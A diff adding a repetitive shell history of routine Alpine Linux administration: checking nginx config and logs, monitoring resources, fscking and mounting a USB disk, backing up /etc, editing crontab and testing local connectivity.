@@ -1,0 +1,8000 @@
+top
+df -h
+uptime
+ps -ef
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+free -h
+top
+df -h
+uptime
+ps -ef
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+cd /tmp
+rm *
+rm cache/*
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+ping 8.8.8.
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost
+curl -v http://localhost/index.html
+ss -tulnp
+netstat -tulnp
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+last -50
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+free -h
+top
+df -h
+uptime
+ps -ef
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+ss -ltnp
+netstat -tulpn
+dig +short alpinelinux.org
+nslookup alpinelinux.org
+nc -v localhost 80
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+last -20
+w
+free -h
+top
+df -h
+uptime
+ps -ef
+cd /tmp
+rm *
+rm cache/*
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+free -h
+top
+df -h
+uptime
+ps -ef
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+cd /tmp
+rm *
+rm cache/*
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+crontab -l
+crontab -e
+crontab -l
+crontab -e
+crontab -l
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+crontab -l
+crontab -e
+crontab -l
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+exit
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+free -h
+top
+df -h
+uptime
+ps -ef
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+crontab -l
+crontab -e
+crontab -l
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+crontab -l
+crontab -e
+crontab -l
+exit
+crontab -l
+crontab -e
+crontab -l
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+free -h
+top
+df -h
+uptime
+ps -ef
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+free -h
+top
+df -h
+uptime
+ps -ef
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+free -h
+top
+df -h
+uptime
+ps -ef
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+last -20
+w
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+tail -n 100 /var/log/messages
+tail /var/log/nginx/errors.log
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+last -20
+w
+crontab -l
+crontab -e
+crontab -l
+crontab -e
+crontab -l
+ping 8.8.8.
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost
+curl -v http://localhost/index.html
+ss -tulnp
+netstat -tulnp
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+exit
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+apk update
+apk upgrade
+reboot
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+crontab -l
+crontab -e
+crontab -l
+apk update
+apk upgrade
+reboot
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+last -20
+w
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+apk update
+apk upgrade
+reboot
+exit
+apk update
+apk upgrade
+reboot
+last -20
+w
+free -h
+top
+df -h
+uptime
+ps -ef
+cd /tmp
+rm *
+rm cache/*
+free -h
+top
+df -h
+uptime
+ps -ef
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+apk update
+apk upgrade
+reboot
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck -y /dev/sdb1
+fsck /dev/sbb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+exit
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+ping 8.8.8.
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost
+curl -v http://localhost/index.html
+ss -tulnp
+netstat -tulnp
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+exit
+last -20
+w
+free -h
+top
+df -h
+uptime
+ps -ef
+crontab -l
+crontab -e
+crontab -l
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+free -h
+top
+df -h
+uptime
+ps -ef
+last -20
+w
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+last -20
+w
+apk update
+apk upgrade
+reboot
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+free -h
+top
+df -h
+uptime
+ps -ef
+cd /tmp
+rm *
+rm cache/*
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+last -20
+w
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+crontab -l
+crontab -e
+crontab -l
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+apk update
+apk upgrade
+reboot
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck -y /dev/sdb1
+fsck /dev/sbb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+crontab -l
+crontab -e
+crontab -l
+crontab -e
+crontab -l
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+cd /tmp
+rm *
+rm cache/*
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+crontab -l
+crontab -e
+crontab -l
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+free -h
+top
+df -h
+uptime
+ps -ef
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+cd /tmp
+rm *
+rm cache/*
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+cd /tmp
+rm *
+rm cache/*
+apk update
+apk upgrade
+reboot
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck -y /dev/sdb1
+fsck /dev/sbb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+free -h
+top
+df -h
+uptime
+ps -ef
+mkdir /backup
+mount /dev/sdb1 /backup
+tar czvf backup.tar.gz /etc
+tar -czf /backup/etc.tar.gz /etc
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+tar -xzvf /backup/etc-backup.tar.gz -C /tmp/test_restore/
+umount /backup
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+last -20
+w
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck -y /dev/sdb1
+fsck /dev/sbb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+exit
+apk update
+apk upgrade
+reboot
+tail -n 100 /var/log/messages
+tail /var/log/nginx/errors.log
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+vi /etc/nginx/nginx.conf
+vi /app/etc/nginx/nginx.conf
+nginx -s reload
+free -h
+top
+df -h
+uptime
+ps -ef
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+cd /tmp
+rm *
+rm cache/*
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+rc-service nginx restart
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s relaod
+nginx -s reload
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+free -h
+top
+df -h
+uptime
+ps -ef
+free -h
+top
+df -h
+uptime
+ps -ef
+apk update
+apk upgrade
+reboot
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+ss -ltnp
+netstat -tulpn
+dig +short alpinelinux.org
+nslookup alpinelinux.org
+nc -v localhost 80
+apk update
+apk upgrade
+reboot
+tail -n 100 /var/log/messages
+tail /var/log/nginx/errors.log
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+crontab -l
+crontab -e
+crontab -l
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+crontab -l
+crontab -e
+crontab -l
+crontab -e
+crontab -l
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+last -20
+w
+crontab -l
+crontab -e
+crontab -l
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+apk update
+apk upgrade
+reboot
+apk update
+apk upgrade
+reboot
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+tail -f /var/log/nginx/access.log
+tail -f /var/log/nginx/error.log
+less /var/log/messages
+free -h
+top
+df -h
+uptime
+ps aux | grep nginx
+crontab -l
+crontab -e
+crontab -l
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+exit
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
+curl -v "http://127.0.0.1:80/app/test?user=100"
+netstat -tulnp
+free -h
+top
+df -h
+uptime
+ps -ef
+crontab -l
+crontab -e
+crontab -l
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+tail -n 100 /var/log/messages
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+crontab -l
+crontab -e
+crontab -l
+free -h
+top
+df -h
+uptime
+ps -ef
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+curl http://localhost
+curl http://127.0.0.1
+exit
+crontab -l
+crontab -e
+crontab -l
+free -h
+top
+df -h
+uptime
+ps -ef
+apk update
+apk upgrade
+reboot
+free -h
+top
+df -h
+uptime
+ps -ef
+exit
+mount | grep /dev
+df -h
+umount /dev/sdb1
+ls /dev/sd*
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+tail -n 100 /var/log/messages
+tail /var/log/nginx/errors.log
+tail /var/log/nginx/error.log
+less /var/log/messages
+cat /var/log/messages | grep error
+cat /var/log/messages | grep -i fail
+apk update
+apk upgrade
+reboot
+cd /tmp
+rm *
+rm cache/*
+mkdir /backup
+mount /dev/sdb1 /backup
+tar -czf /backup/etc-backup.tar.gz /etc
+ls -lh /backup
+tar tzf /backup/etc-backup.tar.gz | head
+umount /backup
+exit
+mount | grep /dev
+df -h
+umount /dev/sdb1
+fsck /dev/sdb1
+fsck /dev/sdb1
+mount /dev/sdb1 /mnt/usb
+ls /mnt/usb
+ip a
+ping -c 4 1.1.1.1
+wget http://localhost
+netstat -an
+nslookup alpinelinux.org
+nc -zv localhost 80
+apk update
+apk upgrade
+reboot
+vi /app/etc/nginx/nginx.conf
+vi /app/etc/nginx/conf.d/default.conf
+nginx -t
+nginx -s reload
+apk update
+apk upgrade
+reboot
+ping 8.8.8.8
+wget localhost
+wget 127.0.0.1:80
+curl -v http://localhost/index.html
